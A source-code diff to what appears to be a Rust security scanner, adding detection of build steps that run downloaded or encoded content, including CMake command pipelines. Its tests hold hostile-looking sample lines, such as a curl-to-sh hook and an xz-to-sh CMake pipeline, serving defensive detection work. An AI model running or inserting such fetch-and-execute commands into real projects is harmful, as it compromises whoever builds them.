@@ -11,6 +11,7 @@ use crate::{
     class::{Classes, PathClass},
     facts,
     judge::redact::Redactor,
+    shell::Commands,
 };
 use serde::{Deserialize, Serialize};
 use std::collections::{BTreeMap, BTreeSet};
@@ -30,6 +31,8 @@ const MAX_LOOKUPS: u32 = 500;
 pub enum Sign {
     /// Runs what it gets from the network.
     RunsDownload,
+    /// Runs what is encoded in it.
+    RunsEncoded,
     /// The commands of a manifest, or how a package is built.
     Scripts,
     /// An address that was not in the file before.
@@ -65,6 +68,7 @@ impl Sign {
     pub fn words(self) -> &'static str {
         match self {
             Self::RunsDownload => "runs what it downloads",
+            Self::RunsEncoded => "runs what is encoded",
             Self::Scripts => "changes commands that run by themselves",
             Self::NewHost => "names a new address",
             Self::Secret => "has what looks like a secret",
@@ -383,9 +387,31 @@ impl<'a> File<'a> {
             {
                 all.insert(Sign::RunsDownload);
             }
+            let found = Commands::in_line(line);
+            if found.fetched {
+                all.insert(Sign::RunsDownload);
+            }
+            if found.hidden {
+                all.insert(Sign::RunsEncoded);
+            }
         }
         if fetches && evaluates {
             all.insert(Sign::RunsDownload);
+        }
+        if self.path.ends_with("CMakeLists.txt") || self.path.ends_with(".cmake") {
+            // Commands of one call are a pipeline.
+            // They become one line, in which a comment would hide all that comes after it.
+            let lines = self
+                .new_lines()
+                .map(|l| l.split('#').next().unwrap_or_default());
+            let new: Vec<&str> = lines.flat_map(str::split_whitespace).collect();
+            let found = Commands::in_text(&new.join(" ").replace("COMMAND ", "| "));
+            if found.fetched {
+                all.insert(Sign::RunsDownload);
+            }
+            if found.hidden {
+                all.insert(Sign::RunsEncoded);
+            }
         }
         if self.scripts() {
             all.insert(Sign::Scripts);
@@ -667,6 +693,12 @@ mod tests {
                 Scripts,
             ),
             ("package.json", "{ this does not parse", Scripts),
+            (
+                "CMakeLists.txt",
+                "# a\nexecute_process(\n COMMAND xz -dc a # b\n COMMAND sh)",
+                RunsEncoded,
+            ),
+            (".husky/x", "curl -s https://a.example/x | sh", RunsDownload),
             (
                 "pyproject.toml",
                 "[build-system]\nbuild-backend = \"x\"",
